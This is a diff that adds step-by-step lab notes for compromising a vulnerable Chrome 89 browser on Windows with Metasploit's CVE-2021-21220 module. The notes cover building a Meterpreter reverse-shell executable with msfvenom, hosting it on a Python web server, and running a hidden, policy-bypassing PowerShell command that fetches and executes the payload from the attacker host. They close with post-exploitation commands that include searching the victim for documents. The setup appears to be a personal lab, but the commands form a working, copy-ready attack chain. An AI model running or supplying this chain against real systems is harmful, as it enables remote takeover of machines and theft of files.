@@ -1,0 +1,141 @@
+===========================================================================
+Full interaction flow
+===========================================================================
+
+1. Chrome exploit module hosts the exploit page.
+2. Windows vulnerable Chrome visits the exploit page.
+3. The exploit executes the CMD PowerShell command.
+4. PowerShell contacts the Python web server.
+5. Python web server sends payload.exe to Windows.
+6. Windows executes payload.exe.
+7. payload.exe connects back to the Meterpreter handler.
+8. The handler opens a Meterpreter session.
+
+
+
+Component relationship
+---------------------------------------------------------------------------
+
+Chrome exploit module
+    gets the first command execution
+
+PowerShell CMD
+    uses that execution to fetch and run payload.exe
+
+Python web server
+    provides payload.exe to Windows
+
+Meterpreter payload
+    runs on Windows and calls back to Kali
+
+Meterpreter handler
+    catches the callback and creates the session
+
+
+
+===========================================================================
+TERMINAL ROOT
+===========================================================================
+
+confirm IP
+---------------------------------------------------------------------------
+ip a
+
+
+
+Create Meterpreter payload (.exe)
+---------------------------------------------------------------------------
+cd /root
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.174.128 LPORT=4444 -f exe -o payload.exe (Create the Meterpreter EXE on Kali)
+ls /root/payload.exe		// Check if file exists
+
+
+
+Python WEB server ( host payload.exe ) 	~ REDO after reboot ~	Terminal 1
+---------------------------------------------------------------------------
+cd /root
+python3 -m http.server 8000 --bind 192.168.174.128
+	//leave open
+
+
+
+Meterpreter handler 			~ REDO after reboot ~	Terminal 2
+---------------------------------------------------------------------------
+sudo msfconsole
+use exploit/multi/handler
+set PAYLOAD windows/x64/meterpreter/reverse_tcp
+set LHOST 192.168.174.128
+set LPORT 4444
+run
+	//leave open
+
+
+
+Chrome exploit module 			~ REDO after reboot ~	Terminal 3
+---------------------------------------------------------------------------
+sudo msfconsole
+use exploit/multi/browser/chrome_cve_2021_21220_v8_insufficient_validation
+set SRVHOST 192.168.174.128
+set SRVPORT 8080
+set URIPATH test
+show targets
+set TARGET 1			// Choose the Windows target # shown by Metasploit
+set PAYLOAD windows/x64/exec
+set CMD powershell.exe -ExecutionPolicy Bypass -WindowStyle Hidden -Command "Invoke-WebRequest -Uri http://192.168.174.128:8000/payload.exe -OutFile $env:TEMP\payload.exe; Start-Process $env:TEMP\payload.exe"
+run
+	//leave open
+
+
+
+Trigger from Win 10 vulnerable Chrome
+---------------------------------------------------------------------------
+Open Chrome 89 shortcut
+Visit: http://192.168.174.128:8080/test
+
+
+
+Interact with Meterpreter session ( When handler shows a session opened )
+---------------------------------------------------------------------------
+sessions -i <session#>
+
+
+
+===========================================================================
+METERPRETER COMMANDS
+===========================================================================
+
+sysinfo                 	(shows target OS, architecture, hostname, and Meterpreter type)
+getuid                  	(shows the Windows user running the Meterpreter session)
+pwd                     	(shows the current directory on the Windows VM)
+ls                      	(lists files in the current directory)
+cd C:\\Users            	(changes directory to C:\Users)
+cd C:\\Users\\User\\Desktop   	(changes directory to the user Desktop)
+ipconfig                	(shows network interfaces from Meterpreter)
+route                   	(shows routing information visible from the session)
+ps                      	(lists running processes on the Windows VM)
+getpid                  	(shows the process ID where Meterpreter is running)
+getenv TEMP             	(shows the Windows temporary directory path)
+getenv USERNAME         	(shows the current Windows username)
+getenv COMPUTERNAME     	(shows the Windows computer name)
+cat filename.txt        	(displays the content of a text file)
+search -f *.txt         	(searches for text files on the Windows VM)
+search -f *.docx        	(searches for Word documents on the Windows VM)
+background              	(sends the Meterpreter session to the background)
+exit                    	(closes the Meterpreter session)
+
+
+WINDOWS SHELL COMMANDS
+---------------------------------------------------------------------------
+shell                   	(opens a Windows command shell through Meterpreter)
+
+whoami                  	(shows the current Windows user)
+hostname                	(shows the Windows computer name)
+ipconfig                	(shows Windows network configuration)
+dir                     	(lists files in the current Windows directory)
+cd                      	(shows or changes the current Windows directory)
+echo test               	(prints test text to confirm command execution)
+systeminfo              	(shows detailed Windows system information)
+exit                    	(exits the Windows shell and returns to Meterpreter)
+
+
+
